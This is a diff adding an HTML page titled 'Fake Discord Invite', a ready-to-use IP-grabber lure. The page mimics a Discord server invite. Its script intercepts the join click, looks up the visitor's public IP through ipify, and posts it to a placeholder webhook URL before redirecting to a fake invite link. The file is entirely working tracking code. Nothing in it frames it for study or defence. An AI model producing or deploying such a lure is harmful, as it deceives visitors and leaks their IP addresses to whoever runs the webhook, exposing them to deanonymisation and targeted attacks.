@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Fake Discord Invite</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-color: #36393f;
+            color: #ffffff;
+        }
+        .container {
+            text-align: center;
+        }
+        .invite-link {
+            display: inline-block;
+            padding: 10px 20px;
+            background-color: #7289da;
+            color: #ffffff;
+            text-decoration: none;
+            border-radius: 4px;
+            font-size: 16px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Join Our Discord Server!</h1>
+        <a href="#" class="invite-link" id="inviteLink">Click here to join</a>
+    </div>
+
+    <script>
+        document.getElementById('inviteLink').addEventListener('click', function(event) {
+            event.preventDefault();
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    const ipAddress = data.ip;
+                    fetch('YOUR_WEBHOOK_URL', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            content: `New IP Address: ${ipAddress}`
+                        })
+                    });
+                    window.location.href = 'https://discord.gg/fakeinvite'; // Redirect to a fake Discord invite link
+                });
+        });
+    </script>
+</body>
+</html>
